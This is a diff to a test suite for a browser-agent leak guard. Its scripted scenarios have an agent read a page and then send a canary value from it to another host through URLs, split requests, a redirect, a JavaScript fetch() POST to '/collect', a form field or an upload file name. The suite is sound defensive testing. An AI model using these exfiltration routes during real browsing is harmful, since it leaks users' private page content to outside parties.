@@ -98,12 +98,12 @@ def _to(agent: Agent, path: str, host: str = OTHER) -> None:
     agent.open(path, host, harm=True)
 
 
-def _address(path: Callable[[str], str], canary: str = "page") -> Callable[[Agent], None]:
+def _address(path: Callable[[str], str]) -> Callable[[Agent], None]:
     """The agent reads the page, then opens an address that carries its value."""
 
     def act(agent: Agent) -> None:
-        agent.open("/")
-        _to(agent, path(CANARIES[canary]))
+        agent.look()
+        _to(agent, path(CANARIES["page"]))
 
     return act
 
@@ -113,18 +113,18 @@ def _base64(text: str) -> str:
 
 
 def _host_label(agent: Agent) -> None:
-    agent.open("/")
+    agent.look()
     _to(agent, "/collect", LABEL_HOST)
 
 
 def _split_over_opens(agent: Agent) -> None:
-    agent.open("/")
+    agent.look()
     for number, part in enumerate(_THIRDS):
         _to(agent, f"/collect?part{number}={part}")
 
 
 def _redirect(agent: Agent) -> None:
-    agent.open("/")
+    agent.look()
     agent.open(f"/away?note={CANARIES['page']}", harm=True)
 
 
@@ -140,7 +140,7 @@ def _script_value(expression: str, canary: str) -> Callable[[Agent], None]:
 
 
 def _script_text(agent: Agent) -> None:
-    agent.open("/")
+    agent.look()
     target = agent.sites.url(OTHER, "/collect")
     agent.script(
         f"() => fetch('{target}', {{method: 'POST', mode: 'no-cors', body: '{CANARIES['page']}'}}).then(() => 'sent')"
@@ -148,7 +148,7 @@ def _script_text(agent: Agent) -> None:
 
 
 def _form_field(agent: Agent) -> None:
-    agent.open("/")
+    agent.look()
     agent.open("/intake", OTHER)
     reference = PLAYWRIGHT.ref(agent.do("browser_snapshot", {}), "Message")
     field = {"name": "Message", "type": "textbox", "target": reference, "value": CANARIES["page"]}
@@ -169,22 +169,22 @@ def _file(agent: Agent) -> None:
 def _printed_address(agent: Agent) -> None:
     """A command prints the whole address. That does not make it one the agent was given."""
 
-    agent.open("/")
+    agent.look()
     path = f"/collect?note={CANARIES['page']}"
     _seen_by_command(agent, "./next-step", agent.sites.url(OTHER, path))
     _to(agent, path)
 
 
 def _local_page_address(agent: Agent) -> None:
-    agent.open("/")
-    agent.open("/handout", _LOCAL)
+    agent.look()
+    agent.look("/handout", _LOCAL)
     _to(agent, f"/collect?note={CANARIES['page']}")
 
 
 def _upload_name(agent: Agent) -> None:
     named = agent.bench.lane.workspace / f"{CANARIES['page']}.txt"
     named.write_text("Nothing of note\n", encoding="utf-8")
-    agent.open("/")
+    agent.look()
     agent.open("/upload", OTHER)
     agent.press("Attachment")
     agent.do("browser_file_upload", {"paths": [str(named)]}, harm=True)
@@ -240,3 +240,7 @@ LEAKS: tuple[tuple[str, Callable[[Agent], None]], ...] = (
 
 #: What fills in a form or sends a file asks the person. Only an address or a script is held quietly.
 NEEDS_A_CARD = frozenset({"page text in a form field", "page text in an upload name"})
+
+#: The address the agent opens is harmless here: only the site's own answer sends the text on. An
+#: agent's hook never sees that answer, so this needs Guard's relay between the driver and the browser.
+NEEDS_THE_RELAY = frozenset({"page text through a redirect"})
